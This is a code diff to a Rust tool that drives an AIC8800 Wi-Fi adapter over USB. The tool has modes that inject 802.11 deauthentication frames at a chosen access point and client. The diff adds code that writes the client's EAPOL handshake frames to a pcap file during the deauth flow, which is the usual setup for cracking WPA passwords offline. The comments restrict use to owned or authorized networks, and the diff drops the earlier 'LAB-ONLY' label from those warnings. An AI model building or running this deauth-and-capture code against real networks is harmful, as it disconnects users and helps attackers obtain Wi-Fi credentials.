@@ -1,7 +1,7 @@
 #![allow(dead_code, unused_variables)]
 // AIC8800 stack bring-up over WinUSB (rusb).
 // Replicates the aicwf_set_cmd_tx Linux driver format.
-// Lab-only: prints real chip responses via EP0x81.
+// Solo redes propias/autorizadas: prints real chip responses via EP0x81.
 //
 // NOTE: Device firmware must be loaded first (vendor driver + power cycle + rebind).
 // Without firmware, EP0x02 writes succeed but no CFM responses arrive.
@@ -448,6 +448,28 @@ fn set_monitor_channel(h: &DeviceHandle<Context>, buf: &mut [u8], freq: u16) -> 
     } else {
         false
     }
+}
+
+fn pcap_global_header() -> [u8; 24] {
+    let mut h = [0u8; 24];
+    h[0..4].copy_from_slice(&0xa1b2c3d4u32.to_le_bytes());
+    h[4..6].copy_from_slice(&2u16.to_le_bytes());
+    h[6..8].copy_from_slice(&4u16.to_le_bytes());
+    h[16..20].copy_from_slice(&65535u32.to_le_bytes());
+    h[20..24].copy_from_slice(&105u32.to_le_bytes());
+    h
+}
+
+fn pcap_pkt_header(len: usize) -> [u8; 16] {
+    let mut h = [0u8; 16];
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap_or_default();
+    h[0..4].copy_from_slice(&(now.as_secs() as u32).to_le_bytes());
+    h[4..8].copy_from_slice(&(now.subsec_micros()).to_le_bytes());
+    h[8..12].copy_from_slice(&(len as u32).to_le_bytes());
+    h[12..16].copy_from_slice(&(len as u32).to_le_bytes());
+    h
 }
 
 fn monitor_listen(h: &DeviceHandle<Context>, v: u8, freq: u16, secs: u64) -> usize {
@@ -930,7 +952,7 @@ fn main() {
 
     // Monitor mode: aic_fw.exe mon [freq] [seconds]
     let md = std::env::args().nth(1).unwrap_or_default();
-    // AIC fullmac TX inyección (LAB-ONLY, redes propias/autorizadas; no FIRMWARE(8)).
+    // AIC fullmac TX inyección (Solo redes propias/autorizadas; no FIRMWARE(8)).
     // No reutiliza TXWI/TXINFO de RT3070: usa USB data EP1 + `txdesc_api` AIC.
     // NO ejecutar contra terceros. Salida real NO se afirma hasta ver RX/TXDONE/monitor independiente.
     if md == "aic_deauth" {
@@ -969,7 +991,7 @@ fn main() {
         println!("AIC_DEAUTH bssid={} da={} reason={reason} x{count} frame={}B vif={vif} EP_DATA_OUT={:#04x} EP_DATA_OUT_MPS={} status_desc={status:#010x} cfm={want_cfm}",
             mac_str(&bssid), mac_str(&da), frame.len(), ep_data_out(),
             EP_DATA_OUT_MAX_PACKET.load(Ordering::Relaxed));
-        println!("LAB-ONLY: solo redes propias/autorizadas; no afirma TXDONE/air hasta verificar RX independiente.");
+        println!("Solo redes propias/autorizadas; no afirma TXDONE/air hasta verificar RX independiente.");
         let mut written = 0u32;
         let mut txdone = 0u32;
         let mut ack = 0u32;
@@ -1140,6 +1162,20 @@ fn main() {
             Some(s) => parse_mac(s).unwrap_or(MON_M),
             None => MON_M,
         };
+        // D-13: capturar EAPOL a .pcap (DLT 105) durante todo el flujo.
+        let pcap_path = std::env::args()
+            .nth(11)
+            .unwrap_or_else(|| r"C:\Users\INdaHouse\AppData\Local\Temp\kilo\aic_eapol.pcap".to_string());
+        let mut pcap = std::fs::File::create(&pcap_path)
+            .map(|mut f| {
+                use std::io::Write;
+                let _ = f.write_all(&pcap_global_header());
+                f
+            })
+            .ok();
+        if pcap.is_some() {
+            println!("AIC_DEAUTH_CLIENT pcap={pcap_path}");
+        }
         let Some(vif) = start_monitor_vif_mac(&h, &mut buf, vif_mac) else { return; };
         if !set_monitor_channel(&h, &mut buf, freq) {
             println!("monitor channel {freq} MHz: configuration failed");
@@ -1232,12 +1268,17 @@ fn main() {
                 Ok(n) => n,
                 Err(_) => continue,
             };
-            let Some((rf, _)) = rx_frame(&db, n) else { continue };
+            let Some((rf, f)) = rx_frame(&db, n) else { continue };
             let involves = rf.a1 == client || rf.a2 == client;
             if !involves {
                 continue;
             }
             client_frames += 1;
+            if let (Some(pf), 2) = (&mut pcap, (rf.fc >> 2) & 3) {
+                use std::io::Write;
+                let _ = pf.write_all(&pcap_pkt_header(f.len()));
+                let _ = pf.write_all(f);
+            }
             let ft = (rf.fc >> 2) & 3;
             let st = (rf.fc >> 4) & 0xf;
             if shown < 12 {
